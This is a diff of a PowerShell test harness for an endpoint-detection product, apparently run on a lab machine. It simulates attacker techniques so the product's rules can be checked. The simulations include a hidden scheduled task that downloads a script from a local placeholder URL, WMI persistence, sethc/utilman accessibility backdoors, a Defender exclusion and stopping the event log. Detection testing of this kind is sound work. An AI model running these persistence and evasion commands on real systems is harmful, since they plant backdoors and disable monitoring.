@@ -5,9 +5,13 @@ try { Set-DisplayResolution -Width 1600 -Height 900 -Force } catch {}
 $s = Join-Path $raiz 'saida'; $sv = Join-Path $s 'telas'; New-Item -ItemType Directory $sv -Force | Out-Null
 function Nota($n, $b) { $t = ''; try { $t = & $b 2>&1 | Out-String -Width 400 } catch { $t = "ERRO: $_" }; [IO.File]::WriteAllText((Join-Path $s "$n.txt"), $t); Write-Host "== $n"; Write-Host $t }
 $U = 'http://localhost:8787'
-function Le($r) { $c = Invoke-WebRequest "$U/$r" -UseBasicParsing -TimeoutSec 90; [Text.Encoding]::UTF8.GetString($c.RawContentStream.ToArray()) | ConvertFrom-Json }
-function Manda($r, $o, $senha) { $h = @{ 'X-MaisDetect' = '1' }; if ($senha) { $h['X-MaisDetect-Senha'] = $senha }
-  $c = Invoke-WebRequest "$U/$r" -Method Post -Headers $h -ContentType 'application/json' -Body ([Text.Encoding]::UTF8.GetBytes(($o | ConvertTo-Json -Depth 6 -Compress))) -UseBasicParsing -TimeoutSec 300; [Text.Encoding]::UTF8.GetString($c.RawContentStream.ToArray()) | ConvertFrom-Json }
+$script:Ses = ''
+function Entra { $script:Ses = ''; try { $c = Invoke-WebRequest "$U/api/entrar" -Method Post -Body '{}' -ContentType 'application/json' -UserAgent 'MaisDetect-Janela' -Headers @{ 'X-MaisDetect' = '1'; 'X-MaisDetect-Senha' = 'teste' } -UseBasicParsing -TimeoutSec 30; $script:Ses = "$($c.Headers['X-MaisDetect-Sessao'])" } catch { } }
+function Pede($r, $par) { foreach ($v in 1, 2) { if (-not $script:Ses) { Entra }; $h = @{ 'X-MaisDetect' = '1' }; if ($script:Ses) { $h['X-MaisDetect-Sessao'] = $script:Ses }; if ($par.Senha) { $h['X-MaisDetect-Senha'] = $par.Senha }
+  $a = @{ Uri = "$U/$r"; Headers = $h; UseBasicParsing = $true; TimeoutSec = 300 }; if ($par.Corpo) { $a.Method = 'Post'; $a.ContentType = 'application/json'; $a.Body = [Text.Encoding]::UTF8.GetBytes($par.Corpo) }
+  try { $c = Invoke-WebRequest @a; return ([Text.Encoding]::UTF8.GetString($c.RawContentStream.ToArray()) | ConvertFrom-Json) } catch { if ($v -eq 2 -or "$_" -notmatch '401') { throw }; $script:Ses = '' } } }
+function Le($r) { Pede $r @{} }
+function Manda($r, $o, $senha) { Pede $r @{ Corpo = ($o | ConvertTo-Json -Depth 6 -Compress); Senha = $senha } }
 function Mostra-Logs($q) { $r = Le "api/logs?Quantos=300$q"; if ($r.Erro) { "ERRO: $($r.Erro)" }; "total $($r.Total)"; foreach ($x in $r.Itens) { "$($x.Quando) | R$($x.Regra) | $($x.Tipo) | $($x.Gravidade) | $($x.Acao) | $($x.Origem) | $($x.Mensagem)" } }
 # ---- Janela
 Add-Type -AssemblyName System.Drawing, System.Windows.Forms, UIAutomationClient, UIAutomationTypes
@@ -25,7 +29,7 @@ $d = 'C:\ProgramData\MaisDetect'
 $Senha = 'function Test-SenhaDesinstalar([string]$Senha) {'
 function Instalar($pasta, $entrada, $n) { $t0 = Get-Date; [IO.File]::WriteAllText('C:\md\in.txt', $entrada)
   $p = Start-Process cmd.exe -ArgumentList "/c call `"$pasta\mais-detect\Instalar-MaisDetect.cmd`" < C:\md\in.txt > `"$s\$n.txt`" 2>&1" -PassThru -WindowStyle Hidden; $null = $p.Handle; if ($p.WaitForExit(300000)) { "codigo $($p.ExitCode)" } else { 'NAO TERMINOU' }; "$([int]((Get-Date)-$t0).TotalSeconds) s"; (Invoke-WebRequest "$U/api/status" -UseBasicParsing).Headers['X-MaisDetect-Versao'] }
-function Espera-Sentinela { foreach ($i in 1..60) { try { $p = Le 'api/protecao'; if ($p.Sentinela.Rodando -and -not $p.PrecisaAtualizar) { break } } catch {}; Start-Sleep 3 }; $p.Sentinela | Format-List; "precisa atualizar: $($p.PrecisaAtualizar) rw $($p.Ransomware.Ativo) min $($p.Mineracao.Ativo)" }
+function Espera-Sentinela { foreach ($i in 1..60) { try { $p = (Le 'api/protecao').Status; if ($p.Sentinela.Rodando -and -not $p.PrecisaAtualizar) { break } } catch {}; Start-Sleep 3 }; $p.Sentinela | Format-List; "precisa atualizar: $($p.PrecisaAtualizar) rw $($p.Ransomware.Ativo) min $($p.Mineracao.Ativo)" }
 function Regras-Log { $l = (Le 'api/logs?Quantos=300').Itens | Where-Object { $_.Regra -ge 43 -or $_.Regra -in 9, 19, 36, 37 }; foreach ($x in $l) { "$($x.Quando) | R$($x.Regra) | $($x.Tipo) | $($x.Gravidade) | $($x.Acao) | $($x.Usuario) | $($x.Mensagem) | alvo $($x.Alvo)" } }
 Nota '00-preparo' {
   "$((Get-CimInstance Win32_OperatingSystem).Caption) PS $($PSVersionTable.PSVersion)"
@@ -58,7 +62,7 @@ Nota '07-ataques' {
   "44"; schtasks /create /tn "Pasta\TarefaMa" /sc daily /st 03:00 /tr "powershell -w hidden -c iwr http://127.0.0.1:9/a.ps1 -OutFile C:\md\b.ps1" /f
   "45"; $f = New-CimInstance -Namespace root/subscription -ClassName __EventFilter -Property @{ Name = 'mdf'; EventNamespace = 'root/cimv2'; QueryLanguage = 'WQL'; Query = "SELECT * FROM __InstanceModificationEvent WITHIN 3600 WHERE TargetInstance ISA 'Win32_LocalTime' AND TargetInstance.Hour = 25" }
   $c = New-CimInstance -Namespace root/subscription -ClassName CommandLineEventConsumer -Property @{ Name = 'mdc'; CommandLineTemplate = 'cmd.exe /c echo teste' }; New-CimInstance -Namespace root/subscription -ClassName __FilterToConsumerBinding -Property @{ Filter = [Ref]$f; Consumer = [Ref]$c } | Out-Null
-  "46"; $if = 'HKLM:\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Image File Execution Options\sethc.exe'; New-Item $if -Force | Out-Null; New-ItemProperty $if -Name Debugger -Value 'cmd.exe' -Force | Out-Null
+  "46"; $script:if = 'HKLM:\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Image File Execution Options\sethc.exe'; New-Item $script:if -Force | Out-Null; New-ItemProperty $script:if -Name Debugger -Value 'cmd.exe' -Force | Out-Null
   $ut = 'C:\Windows\System32\utilman.exe'; $script:utAntes = (Get-Item $ut).Length; takeown /f $ut | Out-Null; icacls $ut /grant '*S-1-5-32-544:F' | Out-Null; Copy-Item C:\Windows\System32\cmd.exe $ut -Force; "utilman era $utAntes, agora $((Get-Item $ut).Length)"
   "47"; Start-Process C:\md\anydesk.exe 'dorme 5' -WindowStyle Hidden
   "48"; powershell -NoProfile -Command "Add-MpPreference -ExclusionPath C:\Users\Public"; try { (Get-MpPreference).ExclusionPath } catch { "$_" }
@@ -70,8 +74,8 @@ Nota '07-ataques' {
 Import-Module "$env:ProgramFiles\MaisDetect\protect\MaisDetect.Protect.psd1" -Force
 Nota '08-desfazer' { foreach ($a in @(Get-MDAction -Status Ativa | Where-Object { $_.Tipo -eq 'ItemInicializacao' })) { "$($a.Alvo): $($a.Motivo)"; Undo-MDAction -Id $a.Id -Confirm:$false }
   Get-ItemProperty 'HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\Run' | Format-List Mau; "tarefa: $([bool](Get-ScheduledTask -TaskName TarefaMa -ErrorAction SilentlyContinue))"; Start-Sleep 130; "depois de 2 min: Mau $((Get-ItemProperty 'HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\Run').Mau)"; "avisos 43/44/46: $(@((Le 'api/logs?Quantos=300').Itens | Where-Object { $_.Regra -in 43, 44, 46 }).Count)"
-  Remove-ItemProperty 'HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\Run' -Name Mau; Remove-Item $if -Recurse -Force -ErrorAction SilentlyContinue }
-Nota '09-log-parado' { "51 pelo comando"; net stop eventlog /y; Start-Sleep 12; "servico: $((Get-Service EventLog).Status)"; "51 sem comando"; Stop-Service EventLog -Force; Start-Sleep 150; "servico: $((Get-Service EventLog).Status)"
+  Remove-ItemProperty 'HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\Run' -Name Mau; Remove-Item $script:if -Recurse -Force -ErrorAction SilentlyContinue }
+Nota '09-log-parado' { "51 pelo comando"; net stop eventlog /y; Start-Sleep 12; "servico: $((Get-Service EventLog).Status)"; "51 sem comando"; (New-Object ServiceProcess.ServiceController EventLog).Stop(); Start-Sleep 150; "servico: $((Get-Service EventLog).Status)"
   "a escuta voltou?"; Start-Process C:\md\winword.exe 'abre cmd.exe /c ping -n 10 127.0.0.1' -WindowStyle Hidden; Start-Sleep 25; Regras-Log | Select-Object -First 12 }
 Nota '10-aprendizado' { $f = "$d\registros\comportamento.json"; Start-Sleep 1; if (Test-Path $f) { $j = [IO.File]::ReadAllText($f) | ConvertFrom-Json; "inicio $($j.Inicio) dias $($j.Dias) programas $($j.Programas.Count) internet $(@($j.Programas | Where-Object Internet).Count) contas $($j.Contas.Count) envio $($j.Envio.Count) tamanho $((Get-Item $f).Length)"; $j.Programas | Select-Object -First 5 | Format-Table -AutoSize } else { 'SEM ARQUIVO' }
   Get-MDLearningStatus | Format-List; Get-CimInstance Win32_Process -Filter "Name='powershell.exe'" | ForEach-Object { "$($_.ProcessId) cpu $([int](($_.KernelModeTime + $_.UserModeTime) / 1e7)) s mem $([int]($_.WorkingSetSize / 1MB)) MB vida $([int]((Get-Date) - $_.CreationDate).TotalSeconds) s $($_.CommandLine)" } }
